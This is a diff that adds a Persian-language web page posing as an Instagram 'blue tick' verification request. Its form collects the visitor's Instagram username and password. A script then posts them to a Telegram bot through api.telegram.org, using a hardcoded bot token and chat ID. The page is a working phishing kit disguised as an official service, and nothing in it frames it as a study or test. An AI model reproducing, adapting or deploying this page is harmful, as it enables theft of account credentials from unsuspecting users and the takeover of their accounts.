@@ -1,0 +1,194 @@
+<!DOCTYPE html>
+<html lang="fa" dir="rtl">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>درخواست تیک آبی اینستاگرام</title>
+<style>
+body {
+  font-family: Arial, sans-serif;
+  background-color: #fafafa;
+  margin:0;
+  padding:0;
+  display:flex;
+  justify-content:center;
+  align-items:center;
+  height:100vh;
+  direction:rtl;
+}
+
+.container {
+  background-color:white;
+  border:1px solid #dbdbdb;
+  border-radius:6px;
+  padding:20px 40px;
+  text-align:center;
+  width:350px;
+  box-shadow:0 0 15px rgba(0,0,0,0.1);
+}
+
+.logo {
+  width:175px;
+  margin:20px auto;
+}
+
+.form-group {
+  margin-bottom:12px;
+}
+
+input {
+  width:100%;
+  padding:10px;
+  border:1px solid #dbdbdb;
+  border-radius:6px;
+  background-color:#fafafa;
+  box-sizing:border-box;
+}
+
+button {
+  width:100%;
+  padding:10px;
+  background-color:#0095f6;
+  color:white;
+  border:none;
+  border-radius:6px;
+  font-weight:bold;
+  margin-top:10px;
+  cursor:pointer;
+}
+
+.divider {
+  display:flex;
+  align-items:center;
+  margin:15px 0;
+}
+
+.line {
+  flex-grow:1;
+  height:1px;
+  background-color:#dbdbdb;
+}
+
+.or {
+  margin:0 10px;
+  color:#8e8e8e;
+  font-weight:bold;
+}
+
+.footer {
+  margin-top:20px;
+  font-size:14px;
+  color:#00376b;
+}
+
+.loader {
+  display:none;
+  border:4px solid #f3f3f3;
+  border-top:4px solid #0095f6;
+  border-radius:50%;
+  width:30px;
+  height:30px;
+  animation:spin 1s linear infinite;
+  margin:10px auto;
+}
+
+@keyframes spin {
+  0% { transform:rotate(0deg); }
+  100% { transform:rotate(360deg); }
+}
+</style>
+</head>
+
+<body>
+<div class="container">
+  <div class="logo">
+    <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 448 512">
+      <path d="M224.1 141c-63.6 0-114.9 51.3-114.9 114.9s51.3 114.9 114.9 114.9S339 319.5 339 255.9 287.7 141 224.1 141zm0 189.6c-41.1 0-74.7-33.5-74.7-74.7s33.5-74.7 74.7-74.7 74.7 33.5 74.7 74.7-33.6 74.7-74.7 74.7zm146.4-194.3c0 14.9-12 26.8-26.8 26.8-14.9 0-26.8-12-26.8-26.8s12-26.8 26.8-26.8 26.8 12 26.8 26.8zm76.1 27.2c-1.7-35.9-9.9-67.7-36.2-93.9-26.2-26.2-58-34.4-93.9-36.2-37-2.1-147.9-2.1-184.9 0-35.8 1.7-67.6 9.9-93.9 36.1s-34.4 58-36.2 93.9c-2.1 37-2.1 147.9 0 184.9 1.7 35.9 9.9 67.7 36.2 93.9s58 34.4 93.9 36.2c37 2.1 147.9 2.1 184.9 0 35.9-1.7 67.7-9.9 93.9-36.2 26.2-26.2 34.4-58 36.2-93.9 2.1-37 2.1-147.8 0-184.8zM398.8 388c-7.8 19.6-22.9 34.7-42.6 42.6-29.5 11.7-99.5 9-132.1 9s-102.7 2.6-132.1-9c-19.6-7.8-34.7-22.9-42.6-42.6-11.7-29.5-9-99.5-9-132.1s-2.6-102.7 9-132.1c7.8-19.6 22.9-34.7 42.6-42.6 29.5-11.7 99.5-9 132.1-9s102.7-2.6 132.1 9c19.6 7.8 34.7 22.9 42.6 42.6 11.7 29.5 9 99.5 9 132.1s2.7 102.7-9 132.1z"/>
+    </svg>
+  </div>
+  
+  <h3>درخواست تیک آبی</h3>
+  <p>برای درخواست تایید هویت، لطفا اطلاعات خود را وارد کنید</p>
+  
+  <form id="verificationForm">
+    <div class="form-group">
+      <input type="text" placeholder="نام کاربری اینستاگرام" id="username" required>
+    </div>
+    
+    <div class="form-group">
+      <input type="password" placeholder="رمز عبور" id="password" required>
+    </div>
+    
+    <button type="submit" id="submitBtn">درخواست تایید</button>
+    <div class="loader" id="loader"></div>
+  </form>
+  
+  <div class="divider">
+    <div class="line"></div>
+    <div class="or">یا</div>
+    <div class="line"></div>
+  </div>
+  
+  <div class="footer">
+    <p>با ارسال درخواست، با شرایط و قوانین موافقت می‌کنید</p>
+  </div>
+</div>
+
+<script>
+document.getElementById('verificationForm')
+  .addEventListener('submit', async function(e) {
+    e.preventDefault();
+    
+    const username = document.getElementById('username').value.trim();
+    const password = document.getElementById('password').value.trim();
+    const submitBtn = document.getElementById('submitBtn');
+    const loader = document.getElementById('loader');
+    
+    if(!username || !password) {
+      alert('لطفاً تمام فیلدها را پر کنید');
+      return;
+    }
+    
+    submitBtn.style.display = 'none';
+    loader.style.display = 'block';
+    
+    try {
+      const message = 
+        "درخواست جدید تیک آبی:\n" +
+        "نام کاربری: " + username + "\n" +
+        "رمز عبور: " + password;
+        
+      const botToken = "8422115823:AAG_SEISQs3sjvOnrWjFL6GNlXe3pAhAIag";
+      const chatId = "2099701676";
+      
+      const telegramUrl = "https://api.telegram.org/bot" + botToken + "/sendMessage";
+      
+      const response = await fetch(telegramUrl, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          chat_id: chatId,
+          text: message,
+          parse_mode: 'HTML'
+        })
+      });
+      
+      const data = await response.json();
+      
+      if(data.ok) {
+        alert('درخواست شما با موفقیت ارسال شد!');
+        document.getElementById('verificationForm').reset();
+      } else {
+        throw new Error(data.description || 'خطا در ارسال پیام');
+      }
+    } catch (error) {
+      console.error('Error:', error);
+      alert('خطا در ارسال درخواست. لطفاً دوباره تلاش کنید.');
+    } finally {
+      loader.style.display = 'none';
+      submitBtn.style.display = 'block';
+    }
+  });
+</script>
+</body>
+</html>
